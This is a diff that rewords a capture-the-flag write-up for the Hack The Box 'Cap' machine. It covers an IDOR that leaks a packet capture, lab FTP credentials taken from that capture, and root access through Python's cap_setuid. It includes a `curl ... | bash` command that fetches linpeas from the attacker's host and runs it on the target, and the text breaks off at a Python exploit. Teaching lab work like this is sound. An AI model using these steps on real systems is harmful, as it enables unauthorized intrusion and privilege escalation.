@@ -12,7 +12,7 @@ last_updated: 2025-09-10
 ---
 
 
-Machine Info by HTB: Cap is an easy difficulty Linux machine running an HTTP server that performs administrative functions including performing network captures. Improper controls result in Insecure Direct Object Reference (IDOR) giving access to another user's capture. The capture contains plaintext credentials and can be used to gain foothold. A Linux capability is then leveraged to escalate to root.
+From HTB's Machine Info, Cap is easy difficulty and is a Linux box. It has an HTTP server that allows you to perform administrative tasks such as network captures. There are no proper controls to prevent viewing another user's network capture (Insecure Direct Object Reference). The capture contains plaintext credentials that you can use to get some kind of foothold. Then you can use some Linux capability to get root.
 
 ## Enumeration
 
@@ -24,7 +24,7 @@ nmap -sCV -A -p- -T4 10.10.10.245
 
 ![Nmap scan results showing open ports 21 (FTP), 22 (SSH), and 80 (HTTP) on the target machine](/assets/cap/scan.png){:loading="lazy"}
 
-We can see here that we have 3 open ports with 3 key services running on them. We will see if we can take something interesting from any of them.
+There are 3 ports open here, and 3 key services listening on them. Perhaps we can take something interesting from one of them.
 
 ### FTP
 
@@ -34,13 +34,13 @@ As login fails we can conclude that anonymous login is disabled.
 
 ### HTTP
 
-If we access `10.10.10.245` we can see a dashboard, on `/ip` and `/netstat` we can see the output of these commands. So we have here an interesting point.
+Visiting `10.10.10.245` shows us a dashboard, and we can also view the results of the `ip` and `netstat` commands at `/ip` and `/netstat`, respectively. This seems to be an interesting vulnerability.
 
 ![Web dashboard interface showing network security monitoring panel with various metrics](/assets/cap/dashboard.png){:loading="lazy"}
 
 ![Netstat output page displaying active network connections and listening ports](/assets/cap/netstat.png){:loading="lazy"}
 
-On `http://10.10.10.245/data/2` we have a very clear Insecure Direct Object Reference (IDOR), if we try to access `/0` we can get real data from another user and download it.
+Looking at `http://10.10.10.245/data/2`, we can see that there's a very obvious IDOR vulnerability. If we try to access `/0` we are actually able to download data belonging to another user.
 
 ![IDOR vulnerability exploitation accessing data endpoint 0 showing downloadable pcap file](/assets/cap/data_0.png){:loading="lazy"}
 
@@ -50,7 +50,7 @@ This gives us the file `0.pcap`. So a packet capture file that we can analyze wi
 
 ![Wireshark packet analysis revealing FTP credentials in cleartext: username nathan and password](/assets/cap/wireshark.png){:loading="lazy"}
 
-We found some unencrypted traffic with the `FTP` credentials `nathan Buck3tH4TF0RM3!`. If we access the `FTP` server with these credentials we can access the following flag:
+There was some unencrypted traffic that contained the `FTP` credentials `nathan Buck3tH4TF0RM3!`. Using those, we can log into the `FTP` server and get the following flag:
 
 ![FTP session with nathan credentials showing user.txt flag file in home directory](/assets/cap/ftp_file.png){:loading="lazy"}
 
@@ -62,13 +62,17 @@ Bingo, we are inside the host.
 
 ## Privilege Escalation
 
-Now that we are inside we'll use the `linpeas.sh` script to see possible Privilege Escalation vectors. We have to open an HTTP server with `sudo python3 -m http.server 80` (Has to be on the same location that our script). And then we execute `curl http://10.10.14.50/linpeas.sh | bash` on the target machine (IP is our HTB VPN IP).
+Once inside, let's run the `linpeas.sh` script to look for possible privilege escalation vectors.
+
+To do this, we first need to start up an HTTP server on the same location that our script is, using `sudo python3 -m http.server 80`
+
+Then on the target machine we simply run `curl http://10.10.14.50/linpeas.sh | bash` (assuming 10.10.14.50 is our HTB VPN IP)
 
 ![Linpeas output highlighting cap_setuid capability on Python 3.8 binary as privilege escalation vector](/assets/cap/linpeas.png){:loading="lazy"}
 
-If we focus on orange and red alerts (95% vectors) we found that this machine is vulnerable to CVE-2021-3560 and /usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip.
+Looking at just orange and red alerts (95% of vectors) it's vulnerable to CVE-2021-3560 and /usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip.
 
-After reviewing both vulnerabilities we can conclude that the Python one is way easier to exploit that CVE-2021-3560. If we see the documentation we can see that `cap_setuid` allows the process to gain setuid priveleges without being root. So this allows us to switch uid to 0 (root uid).
+Looking at these two vulnerabilities, it seems to me that the one with Python is much easier to exploit. From what I can tell, `cap_setuid` allows a process to gain setuid privileges. So, perhaps, we can switch the uid of the process to 0 (root uid).
 
 ```python
 import os
